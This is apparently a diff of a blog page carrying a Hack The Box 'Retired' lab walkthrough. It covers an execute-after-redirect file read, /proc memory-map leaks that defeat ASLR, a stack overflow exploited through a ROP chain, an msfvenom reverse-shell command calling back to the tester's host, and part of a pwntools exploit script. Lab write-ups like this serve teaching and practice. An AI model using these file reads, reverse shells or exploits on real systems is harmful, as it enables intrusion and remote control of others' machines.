ain-content","tabIndex":-1,"className":"article-main","children":[["$","article",null,{"className":"writing-article","children":[["$","header",null,{"className":"article-hero shell","children":[["$","div",null,{"className":"article-hero-copy","children":[["$","nav",null,{"className":"article-breadcrumb","aria-label":"Breadcrumb","children":[["$","$La",null,{"href":"/writing","children":"Writing"}],["$","span",null,{"aria-hidden":"true","children":"/"}],["$","$La",null,{"href":"/writing/?category=labs#writing-search-title","children":"Hack The Box"}]]}],["$","p",null,{"className":"page-eyebrow","children":"Hack The Box"}],["$","h1",null,{"children":"Hack The Box: Retired Walkthrough"}],["$","p",null,{"className":"article-dek","children":"Execute-after-redirect file reads leaked the license service binary and live memory map for a ROP foothold, a backup symlink exposed dev's SSH key, and a capable helper registered a binfmt_misc rule that inherited root from a setuid binary."}],["$","aside",null,{"className":"article-signal-deck article-record-summary article-record-summary-htb","data-article-signal-kind":"lab","aria-label":"Article summary","children":[null,[["$","div",null,{"className":"article-record-summary-heading","children":[["$","span",null,{"children":"Authorized retired lab"}],["$","strong",null,{"children":"Retired"}],["$","small",null,{"children":"Linux · Medium"}]]}],["$","dl",null,{"children":[["$","div",null,{"children":[["$","dt",null,{"children":"Status"}],["$","dd",null,{"children":"Retired"}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Verified"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-07-12","children":"12 Jul 2026"}]}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Published"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-06-11T11:46:58.000Z","children":"11 Jun 2026"}]}]]}]]}],["$","div",null,{"className":"article-record-summary-source","children":[["$","span",null,{"children":["Abdullah Kareem",". This walkthrough covers an authorized lab. Use these techniques only on systems you own or are explicitly authorized to test."]}],["$","a",null,{"href":"https://www.hackthebox.com/machines/retired","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]],null,null]}]]}],["$","figure",null,{"className":"article-cover article-cover-machine","children":[["$","div",null,{"className":"article-cover-art","children":["$","img",null,{"src":"/writing/covers/hackthebox-retired-walkthrough.webp","width":300,"height":300,"alt":"Hack The Box Retired machine avatar","loading":"eager","decoding":"async","fetchPriority":"high"}]}],"$L2b"]}]]}],"$L2c","$L2d"]}],"$L2e"]}],"$L2f","$L30"]
-31:"ArticleReadingGuide"
-32:I[8945,["500","$8","851","$9"],"$31"]
-2b:["$","figcaption",null,{"children":[["$","span",null,{"children":"Official Retired machine artwork, used for identification. Hack The Box is not affiliated with CyberKareem."}],["$","a",null,{"href":"https://www.hackthebox.com/machines/retired","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official Hack The Box machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]
-2c:["$","div",null,{"className":"article-rule"}]
-33:T87ac,<p><strong>Difficulty:</strong> Medium | <strong>OS:</strong> Linux | <strong>IP:</strong> 10.129.227.96</p>
+21:[["$","header",null,{"className":"site-header","children":[["$","div",null,{"className":"shell header-inner","children":[["$","$Ld",null,{"className":"brand","href":"/","aria-label":"CyberKareem home","children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","nav",null,{"className":"desktop-nav","aria-label":"Primary navigation","children":[["$","$Ld","/projects",{"href":"/projects","aria-current":"$undefined","children":"Projects"}],["$","$Ld","/research",{"href":"/research","aria-current":"$undefined","children":"Research"}],["$","$Ld","/writing",{"href":"/writing","aria-current":"page","children":"Writing"}],["$","$Ld","/services",{"href":"/services","aria-current":"$undefined","children":"Services"}]]}],["$","a",null,{"className":"header-social","href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noopener noreferrer","children":["LinkedIn ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","$Ld",null,{"className":"utility-link","href":"/contact#professional-enquiries","aria-current":"$undefined","children":["Contact ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lf",null,{"items":["$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:0:props:children:4:props:items:0","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:0:props:children:4:props:items:1","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:0:props:children:4:props:items:2","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:0:props:children:4:props:items:3","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:0:props:children:4:props:items:4","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:0:props:children:4:props:items:5"],"activePath":"/writing"}]]}],["$","progress",null,{"className":"article-reading-progress","max":100,"value":0,"aria-label":"Article reading progress"}]]}],["$","main",null,{"id":"main-content","tabIndex":-1,"className":"article-main","children":[["$","article",null,{"className":"writing-article","children":[["$","header",null,{"className":"article-hero shell","children":[["$","div",null,{"className":"article-hero-copy","children":[["$","nav",null,{"className":"article-breadcrumb","aria-label":"Breadcrumb","children":[["$","$Ld",null,{"href":"/writing","children":"Writing"}],["$","span",null,{"aria-hidden":"true","children":"/"}],["$","$Ld",null,{"href":"/writing/?category=labs#writing-finder","children":"Hack The Box"}]]}],["$","p",null,{"className":"page-eyebrow","children":"Hack The Box"}],["$","h1",null,{"children":[["$","span",null,{"className":"article-title-lead","children":"Hack The Box:"}],[" Retired Walkthrough"]]}],["$","p",null,{"className":"article-dek","children":"Execute-after-redirect file reads leaked the license service binary and live memory map for a ROP foothold, a backup symlink exposed dev's SSH key, and a capable helper registered a binfmt_misc rule that inherited root from a setuid binary."}],["$","aside",null,{"className":"article-signal-deck article-record-summary article-record-summary-htb","data-article-signal-kind":"lab","aria-label":"Article summary","children":[null,[["$","div",null,{"className":"article-record-summary-heading","children":[["$","span",null,{"children":"Authorized retired lab"}],["$","strong",null,{"children":"Retired"}],["$","small",null,{"children":["Linux"," · ","Medium"]}]]}],["$","dl",null,{"children":[["$","div",null,{"children":[["$","dt",null,{"children":"Status"}],["$","dd",null,{"children":"Retired"}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Verified"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-07-12","children":"12 Jul 2026"}]}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Published"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-06-11T11:46:58.000Z","children":"11 Jun 2026"}]}]]}]]}],["$","div",null,{"className":"article-record-summary-source","children":[["$","span",null,{"children":["Abdullah Kareem",". This walkthrough covers an authorized lab. Use these techniques only on systems you own or are explicitly authorized to test."]}],["$","a",null,{"href":"https://www.hackthebox.com/machines/retired","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]],null,null]}]]}],["$","figure",null,{"className":"article-cover article-cover-machine","children":["$L2b","$L2c"]}]]}],"$L2d","$L2e"]}],"$L2f"]}],"$L30","$L31"]
+32:"ArticleReadingGuide"
+33:I[8725,["756","$2","851","$3"],"$32"]
+:HL["/writing/covers/hackthebox-retired-walkthrough.webp","image",{"fetchPriority":"high"}]
+2b:["$","div",null,{"className":"article-cover-art","children":["$","img",null,{"src":"/writing/covers/hackthebox-retired-walkthrough.webp","width":300,"height":300,"alt":"Hack The Box Retired machine avatar","loading":"eager","decoding":"async","fetchPriority":"high"}]}]
+2c:["$","figcaption",null,{"children":[["$","span",null,{"children":"Official Retired machine artwork, used for identification. Hack The Box is not affiliated with CyberKareem."}],["$","a",null,{"href":"https://www.hackthebox.com/machines/retired","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official Hack The Box machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]
+2d:["$","div",null,{"className":"article-rule"}]
+34:T9b4e,<p><strong>Difficulty:</strong> Medium | <strong>OS:</strong> Linux | <strong>IP:</strong> 10.129.227.96</p>
 <hr>
 
 
 
 
 <p>Start with how hackers think. Every step follows the same loop:</p>
-<pre tabindex="0" aria-label="Code or terminal block 1"><code>ENUMERATE → UNDERSTAND → IDENTIFY WEAKNESS → EXPLOIT → PIVOT → REPEAT
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 1"><span class="article-code-toolbar" data-language="text"></span><code>ENUMERATE → UNDERSTAND → IDENTIFY WEAKNESS → EXPLOIT → PIVOT → REPEAT
 </code></pre>
 <p>You are not randomly trying things. You are building a mental model of the target system and looking for places where assumptions break down - places where a developer trusted user input, where a script runs with too many privileges, or where memory is not properly bounded.</p>
 <p>Every piece of information you gather is ammunition. A username, a file path, a process ID - these all matter.</p>
 <hr>
 <h2 id="recon-port-scanning">Recon: Port Scanning</h2>
 <h3 id="what-we-ran">What we ran</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 2"><code class="language-bash" data-language="bash">nmap -p- --min-rate 10000 10.129.227.96
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 2"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">nmap -p- --min-rate 10000 10.129.227.96
 nmap -p 22,80 -sCV 10.129.227.96
 </code></pre>
 <h3 id="what-we-found">What we found</h3>
-<pre tabindex="0" aria-label="Code or terminal block 3"><code>22/tcp open  ssh
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 3"><span class="article-code-toolbar" data-language="text"></span><code>22/tcp open  ssh
 80/tcp open  http (nginx)
 </code></pre>
 
 <p>The very first question is: <strong>what attack surface exists?</strong> A port is a door. We need to know which doors are open before we can try to walk through one.</p>
 <ul>
-<li><code>-p-</code> scans ALL 65535 ports (not just the common 1000). Boxes often run services on non-standard ports.</li>
-<li><code>--min-rate 10000</code> speeds up the scan on a lab network where we don't care about noise.</li>
-<li><code>-sCV</code> on the discovered ports runs version detection (<code>-sV</code>) and default scripts (<code>-sC</code>) to extract banners, software versions, and other metadata.</li>
+<li><code class="article-code-short">-p-</code> scans ALL 65535 ports (not just the common 1000). Boxes often run services on non-standard ports.</li>
+<li><code><span class="whole-word">--min</span>-rate 10000</code> speeds up the scan on a lab network where we don't care about noise.</li>
+<li><code class="article-code-short">-sCV</code> on the discovered ports runs version detection (<code class="article-code-short">-sV</code>) and default scripts (<code class="article-code-short">-sC</code>) to extract banners, software versions, and other metadata.</li>
 </ul>
 
 <p>Two ports means a small attack surface. SSH (port 22) is usually not directly exploitable without credentials. HTTP (port 80) is almost always the entry point - web applications are complex, developer-written, and full of bugs. <strong>Start with the web.</strong></p>
@@ -82,28 +86,28 @@ nmap -p 22,80 -sCV 10.129.227.96
 <h2 id="web-enumeration">Web Enumeration</h2>
 <h3 id="what-we-observed">What we observed</h3>
 <p>Visiting <code>http://10.129.227.96/</code> redirects to:</p>
-<pre tabindex="0" aria-label="Code or terminal block 4"><code>/index.php?page=default.html
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 4"><span class="article-code-toolbar" data-language="text"></span><code>/index.php?page=default.html
 </code></pre>
 <p>This is immediately interesting. The URL is telling us:</p>
 <ul>
 <li>The backend is <strong>PHP</strong></li>
-<li>There is a <strong><code>page</code> parameter</strong> that controls what file is loaded</li>
+<li>There is a <strong><code class="article-code-short">page</code> parameter</strong> that controls what file is loaded</li>
 <li>The value is a filename: <code>default.html</code></li>
 </ul>
 
 <p>Any time you see a URL parameter that looks like a filename or path, think: <strong>Local File Inclusion (LFI)</strong>. The server is probably doing something like:</p>
-<pre tabindex="0" aria-label="php code or terminal block 5"><code class="language-php" data-language="php">readfile($_GET['page']);   // or include(), require(), etc.
+<pre data-code-bar role="group" tabindex="0" aria-label="php code, block 5"><span class="article-code-toolbar" data-language="php"></span><code class="language-php" data-language="php">readfile($_GET['page']);   // or include(), require(), etc.
 </code></pre>
 <p>If it's including or reading a file based on user input without proper sanitization, we might be able to make it read files it shouldn't - like <code>/etc/passwd</code> or SSH keys.</p>
 
-<p>A URL parameter named <code>page</code> that takes a filename is a classic sign of <strong>path traversal / LFI</strong>. This is one of the most common web vulnerabilities because developers often need to build templated pages and take shortcuts.</p>
+<p>A URL parameter named <code class="article-code-short">page</code> that takes a filename is a classic sign of <strong>path traversal / LFI</strong>. This is one of the most common web vulnerabilities because developers often need to build templated pages and take shortcuts.</p>
 <hr>
 <h2 id="file-read-vulnerability">File Read Vulnerability</h2>
 <h3 id="testing-the-vulnerability">Testing the vulnerability</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 6"><code class="language-bash" data-language="bash">curl "http://10.129.227.96/index.php?page=/etc/passwd"
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 6"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl "http://10.129.227.96/index.php?page=/etc/passwd"
 </code></pre>
 <h3 id="what-we-got">What we got</h3>
-<pre tabindex="0" aria-label="Code or terminal block 7"><code>root:x:0:0:root:/root:/bin/bash
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 7"><span class="article-code-toolbar" data-language="text"></span><code>root:x:0:0:root:/root:/bin/bash
 ...
 vagrant:x:1000:1000::/vagrant:/bin/bash
 dev:x:1001:1001::/home/dev:/bin/bash
@@ -111,7 +115,7 @@ dev:x:1001:1001::/home/dev:/bin/bash
 <p><strong>It worked.</strong> The server read and returned <code>/etc/passwd</code>. This confirms an <strong>arbitrary file read</strong> vulnerability.</p>
 <h3 id="understanding-the-vulnerability">Understanding the vulnerability</h3>
 <p>Reading <code>index.php</code> itself (by passing <code>page=index.php</code>) reveals the server-side code:</p>
-<pre tabindex="0" aria-label="php code or terminal block 8"><code class="language-php" data-language="php">&lt;?php
+<pre data-code-bar role="group" tabindex="0" aria-label="php code, block 8"><span class="article-code-toolbar" data-language="php"></span><code class="language-php" data-language="php">&lt;?php
 function sanitize_input($param) {
     $param1 = str_replace("../","",$param);
     $param2 = str_replace("./","",$param1);
@@ -130,25 +134,25 @@ readfile($page);
 </code></pre>
 <p>This code tries to prevent traversal by:</p>
 <ol>
-<li>Requiring the path to start with a lowercase letter (<code>^[a-z]</code>)</li>
-<li>Stripping <code>../</code> and <code>./</code></li>
+<li>Requiring the path to start with a lowercase letter (<code class="article-code-short">^[a-z]</code>)</li>
+<li>Stripping <code class="article-code-short">../</code> and <code class="article-code-short">./</code></li>
 </ol>
-<p>But when we pass <code>/etc/passwd</code>, the regex check FAILS (starts with <code>/</code>), yet <code>readfile()</code> is still called after the redirect header is set. PHP sends the redirect header but continues executing - this is called <strong>Execute After Redirect (EAR)</strong>.</p>
-<p>The server sends a 302 redirect but ALSO sends the file contents in the response body. <code>curl</code> follows redirects by default, but by reading the raw response, we get the file.</p>
+<p>But when we pass <code>/etc/passwd</code>, the regex check FAILS (starts with <code class="article-code-short">/</code>), yet <code>readfile()</code> is still called after the redirect header is set. PHP sends the redirect header but continues executing - this is called <strong>Execute After Redirect (EAR)</strong>.</p>
+<p>The server sends a 302 redirect but ALSO sends the file contents in the response body. <code class="article-code-short">curl</code> follows redirects by default, but by reading the raw response, we get the file.</p>
 <h3 id="what-we-learned-from-etc-passwd">What we learned from /etc/passwd</h3>
 <ul>
 <li>Username: <strong>dev</strong> with home <code>/home/dev</code></li>
 <li>This will be our target user</li>
 </ul>
 
-<p>Do not trust a redirect. Many web frameworks and custom PHP code redirect on error but forget to call <code>exit()</code> or <code>die()</code> after setting the redirect header. The response body still contains the result of the remaining code. intercept traffic in Burp or check raw responses with <code>curl</code> without <code>-L</code> to see what's really being returned.</p>
+<p>Do not trust a redirect. Many web frameworks and custom PHP code redirect on error but forget to call <code class="article-code-short">exit()</code> or <code class="article-code-short">die()</code> after setting the redirect header. The response body still contains the result of the remaining code. Intercept traffic in Burp or check raw responses with <code class="article-code-short">curl</code> without <code class="article-code-short">-L</code> to see what's really being returned.</p>
 <hr>
 <h2 id="finding-the-activate-license-binary">Finding the activate_license Binary</h2>
 <h3 id="reading-activate-license-php">Reading activate_license.php</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 9"><code class="language-bash" data-language="bash">curl "http://10.129.227.96/index.php?page=activate_license.php"
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 9"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl "http://10.129.227.96/index.php?page=activate_license.php"
 </code></pre>
 <p>This reveals:</p>
-<pre tabindex="0" aria-label="php code or terminal block 10"><code class="language-php" data-language="php">&lt;?php
+<pre data-code-bar role="group" tabindex="0" aria-label="php code, block 10"><span class="article-code-toolbar" data-language="php"></span><code class="language-php" data-language="php">&lt;?php
 if(isset($_FILES['licensefile'])) {
     $license      = file_get_contents($_FILES['licensefile']['tmp_name']);
     $license_size = $_FILES['licensefile']['size'];
@@ -164,34 +168,34 @@ if(isset($_FILES['licensefile'])) {
 </code></pre>
 <p>The web server receives an uploaded file and forwards it (size first, then content) to a local service on <strong>port 1337</strong>.</p>
 <h3 id="finding-the-process-pid-via-proc-sched-debug">Finding the process PID via /proc/sched_debug</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 11"><code class="language-bash" data-language="bash">curl -s "http://10.129.227.96/index.php?page=/proc/sched_debug" | grep activate_licens
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 11"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s "http://10.129.227.96/index.php?page=/proc/sched_debug" | grep activate_licens
 </code></pre>
 <p>Output:</p>
-<pre tabindex="0" aria-label="Code or terminal block 12"><code> S activate_licens   429   ...
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 12"><span class="article-code-toolbar" data-language="text"></span><code> S activate_licens   429   ...
 </code></pre>
 <p><strong>PID = 429</strong></p>
 <h3 id="why-proc-matters">Why /proc matters</h3>
-<p>On Linux, the <code>/proc</code> filesystem is a virtual filesystem that exposes the kernel's internal state. For every running process, there is a folder <code>/proc/[PID]/</code> containing:</p>
+<p>On Linux, the <code class="article-code-short">/proc</code> filesystem is a virtual filesystem that exposes the kernel's internal state. For every running process, there is a folder <code>/proc/[PID]/</code> containing:</p>
 <ul>
-<li><code>cmdline</code> : what command was used to start it</li>
-<li><code>maps</code> : what memory regions the process has mapped</li>
-<li><code>fd/</code> : open file descriptors</li>
-<li><code>exe</code> : symlink to the executable</li>
+<li><code class="article-code-short">cmdline</code>: what command was used to start it</li>
+<li><code class="article-code-short">maps</code>: what memory regions the process has mapped</li>
+<li><code class="article-code-short">fd/</code>: open file descriptors</li>
+<li><code class="article-code-short">exe</code>: symlink to the executable</li>
 </ul>
-<p>This is a useful source when you have arbitrary file read, because <code>/proc</code> exposes live runtime information about every process on the system.</p>
+<p>This is a useful source when you have arbitrary file read, because <code class="article-code-short">/proc</code> exposes live runtime information about every process on the system.</p>
 <h3 id="downloading-the-binary">Downloading the binary</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 13"><code class="language-bash" data-language="bash">curl "http://10.129.227.96/index.php?page=/usr/bin/activate_license" -o activate_license
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 13"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl "http://10.129.227.96/index.php?page=/usr/bin/activate_license" -o activate_license
 </code></pre>
 <p>We can download the binary itself because our file read has no content-type restriction. The binary is just bytes on disk - we can exfiltrate it.</p>
 
-<p>When you have file read, think beyond just <code>/etc/passwd</code> and SSH keys. The entire filesystem is readable. Running processes expose their binaries, config files, memory maps, and environment variables through <code>/proc</code>. If there's a custom service running, <strong>download its binary</strong> - you can reverse engineer it locally.</p>
+<p>When you have file read, think beyond just <code>/etc/passwd</code> and SSH keys. The entire filesystem is readable. Running processes expose their binaries, config files, memory maps, and environment variables through <code class="article-code-short">/proc</code>. If there's a custom service running, <strong>download its binary</strong> - you can reverse engineer it locally.</p>
 <hr>
 <h2 id="leaking-memory-addresses">Leaking Memory Addresses</h2>
 <h3 id="getting-the-memory-map">Getting the memory map</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 14"><code class="language-bash" data-language="bash">curl -s "http://10.129.227.96/index.php?page=/proc/429/maps"
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 14"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s "http://10.129.227.96/index.php?page=/proc/429/maps"
 </code></pre>
 <p>Key lines from the output:</p>
-<pre tabindex="0" aria-label="Code or terminal block 15"><code>7fba87829000-7fba8784e000 r--p ... /usr/lib/x86_64-linux-gnu/libc-2.31.so
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 15"><span class="article-code-toolbar" data-language="text"></span><code>7fba87829000-7fba8784e000 r--p ... /usr/lib/x86_64-linux-gnu/libc-2.31.so
 7fba879ee000-7fba879fe000 r--p ... /usr/lib/x86_64-linux-gnu/libsqlite3.so.0.8.6
 7ffd2a7ae000-7ffd2a7cf000 rw-p ... [stack]
 </code></pre>
@@ -204,40 +208,40 @@ if(isset($_FILES['licensefile'])) {
 </tr>
 </thead>
 <tbody><tr>
-<td>Libc base</td>
-<td><code>0x7fba87829000</code></td>
+<td>libc base</td>
+<td><code class="article-code-short">0x7fba87829000</code></td>
 </tr>
 <tr>
-<td>Libsqlite3 base</td>
-<td><code>0x7fba879ee000</code></td>
+<td>libsqlite3 base</td>
+<td><code class="article-code-short">0x7fba879ee000</code></td>
 </tr>
 <tr>
-<td>Stack start</td>
-<td><code>0x7ffd2a7ae000</code></td>
+<td>stack start</td>
+<td><code class="article-code-short">0x7ffd2a7ae000</code></td>
 </tr>
 <tr>
-<td>Stack end</td>
-<td><code>0x7ffd2a7cf000</code></td>
+<td>stack end</td>
+<td><code class="article-code-short">0x7ffd2a7cf000</code></td>
 </tr>
 </tbody></table>
 <h3 id="why-these-addresses-matter">Why these addresses matter</h3>
-<p>Modern Linux has <strong>ASLR (Address Space Layout Randomization)</strong> - every time a program starts, its libraries are loaded at random addresses. This is a security mitigation designed to make exploits harder: you can't hardcode an address like <code>system()</code> because it changes on every run.</p>
-<p>BUT - on this machine, <code>activate_license</code> is a forking server. The main process starts once and forks (copies itself) to handle each connection. When you <code>fork()</code>, the child gets an <strong>exact copy of the parent's memory layout</strong>. The addresses in the fork are identical to the parent.</p>
+<p>Modern Linux has <strong>ASLR (Address Space Layout Randomization)</strong> - every time a program starts, its libraries are loaded at random addresses. This is a security mitigation designed to make exploits harder: you can't hardcode an address like <code class="article-code-short">system()</code> because it changes on every run.</p>
+<p>BUT - on this machine, <code>activate_license</code> is a forking server. The main process starts once and forks (copies itself) to handle each connection. When you <code class="article-code-short">fork()</code>, the child gets an <strong>exact copy of the parent's memory layout</strong>. The addresses in the fork are identical to the parent.</p>
 <p>This means: <strong>if we can read the maps of the parent process, the child process that handles our exploit connection will have those same addresses.</strong> ASLR is defeated.</p>
 
 <p>ASLR is not unbreakable. Any information leak that tells you where a library is loaded in memory defeats ASLR. Here, the combination of file read + <code>/proc/[pid]/maps</code> gives us a precise memory map of the live process. This is exactly what we need to build a working exploit.</p>
 <hr>
 <h2 id="downloading-libraries">Downloading Libraries</h2>
-<pre tabindex="0" aria-label="bash code or terminal block 16"><code class="language-bash" data-language="bash">curl -s "http://10.129.227.96/index.php?page=/usr/lib/x86_64-linux-gnu/libc-2.31.so" -o libc-2.31.so
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 16"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s "http://10.129.227.96/index.php?page=/usr/lib/x86_64-linux-gnu/libc-2.31.so" -o libc-2.31.so
 curl -s "http://10.129.227.96/index.php?page=/usr/lib/x86_64-linux-gnu/libsqlite3.so.0.8.6" -o libsqlite3.so.0.8.6
 </code></pre>
 <h3 id="why-we-need-these">Why we need these</h3>
-<p>To build a ROP chain (explained next), we need gadgets - small sequences of instructions that end with <code>ret</code>. These gadgets exist inside the libraries the program uses. We need the <strong>exact library files from the target machine</strong> (not our local copies) because the offsets of gadgets differ between versions and builds.</p>
+<p>To build a ROP chain (explained next), we need gadgets - small sequences of instructions that end with <code class="article-code-short">ret</code>. These gadgets exist inside the libraries the program uses. We need the <strong>exact library files from the target machine</strong> (not our local copies) because the offsets of gadgets differ between versions and builds.</p>
 <hr>
 <h2 id="building-the-buffer-overflow-exploit">Building the Buffer Overflow Exploit</h2>
 <h3 id="the-vulnerability">The vulnerability</h3>
 <p>From reversing <code>activate_license</code> (either with Ghidra or reading the writeup):</p>
-<pre tabindex="0" aria-label="c code or terminal block 17"><code class="language-c" data-language="c">char buffer[512];
+<pre data-code-bar role="group" tabindex="0" aria-label="c code, block 17"><span class="article-code-toolbar" data-language="c"></span><code class="language-c" data-language="c">char buffer[512];
 uint32_t msglen;
 
 read(sockfd, &amp;msglen, 4);         // read 4 bytes for length
@@ -246,24 +250,24 @@ read(sockfd, buffer, msglen);     // read MSGLEN bytes into 512-byte buffer!
 </code></pre>
 <p>The server reads a 4-byte length, converts it to a number, then reads that many bytes into a fixed 512-byte buffer. If we say the message is 1024 bytes long, we write 1024 bytes into a 512-byte buffer - <strong>classic stack buffer overflow</strong>.</p>
 <h3 id="why-there-s-no-easy-path">Why there's no easy path</h3>
-<p>Running <code>checksec</code> on the binary reveals:</p>
-<pre tabindex="0" aria-label="Code or terminal block 18"><code>RELRO:    Full RELRO
+<p>Running <code class="article-code-short">checksec</code> on the binary reveals:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 18"><span class="article-code-toolbar" data-language="text"></span><code>RELRO:    Full RELRO
 Stack:    No canary found
 NX:       NX enabled
 PIE:      PIE enabled
 </code></pre>
 <ul>
-<li><strong>No stack canary</strong> : good for us, the overflow won't be detected</li>
-<li><strong>NX enabled</strong> : bad for us, we cannot execute shellcode directly on the stack</li>
-<li><strong>PIE enabled</strong> : binary loads at random addresses (but we defeated this with the maps leak)</li>
-<li><strong>Full RELRO</strong> : GOT is read-only, no GOT overwrite attacks</li>
+<li><strong>No stack canary</strong>: good for us, the overflow won't be detected</li>
+<li><strong>NX enabled</strong>: bad for us, we cannot execute shellcode directly on the stack</li>
+<li><strong>PIE enabled</strong>: binary loads at random addresses (but we defeated this with the maps leak)</li>
+<li><strong>Full RELRO</strong>: GOT is read-only, no GOT overwrite attacks</li>
 </ul>
 <p>Because NX is enabled, we need <strong>Return Oriented Programming (ROP)</strong>.</p>
 <h3 id="what-is-rop">What is ROP?</h3>
 <p>ROP (Return Oriented Programming) is a technique to execute arbitrary code without injecting new code. Instead, we:</p>
 <ol>
 <li>Overflow the buffer to control the <strong>return address</strong> (what address the function returns to)</li>
-<li>Chain together small snippets of existing code called <strong>gadgets</strong> that end in <code>ret</code></li>
+<li>Chain together small snippets of existing code called <strong>gadgets</strong> that end in <code class="article-code-short">ret</code></li>
 <li>Each gadget does something small (like <code>pop rdi; ret</code> to load a value into a register)</li>
 <li>String them together to call any function with any arguments</li>
 </ol>
@@ -278,16 +282,16 @@ PIE:      PIE enabled
 <ul>
 <li><code>RDI = stack_start</code> (first argument)</li>
 <li><code>RSI = stack_size</code> (second argument)</li>
-<li><code>RDX = 7</code> (third argument - rwx permissions)</li>
-<li>Then call <code>mprotect</code></li>
+<li><code class="article-code-short">RDX = 7</code> (third argument - rwx permissions)</li>
+<li>Then call <code class="article-code-short">mprotect</code></li>
 </ul>
 <p>We use pwntools to find ROP gadgets automatically from the libraries we downloaded.</p>
 <h3 id="generating-shellcode">Generating shellcode</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 19"><code class="language-bash" data-language="bash">msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.10.16.84 LPORT=4444 -f py
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 19"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.10.16.84 LPORT=4444 -f py
 </code></pre>
 <p>This generates x64 shellcode that connects back to our machine and gives us a shell.</p>
 <h3 id="the-exploit-script-exploit-py">The exploit script (exploit.py)</h3>
-<pre tabindex="0" aria-label="python code or terminal block 20"><code class="language-python" data-language="python">from pwn import *
+<pre data-code-bar role="group" tabindex="0" aria-label="python code, block 20"><span class="article-code-toolbar" data-language="python"></span><code class="language-python" data-language="python">from pwn import *
 import requests
 
 context.arch = 'amd64'
@@ -328,83 +332,83 @@ requests.post('http://10.129.227.96/activate_license.php',
 <h3 id="why-offset-520">Why offset = 520?</h3>
 <p>The buffer is 512 bytes, plus 8 bytes of saved RBP = 520 bytes before we reach the return address. We confirmed this with GDB pattern analysis.</p>
 
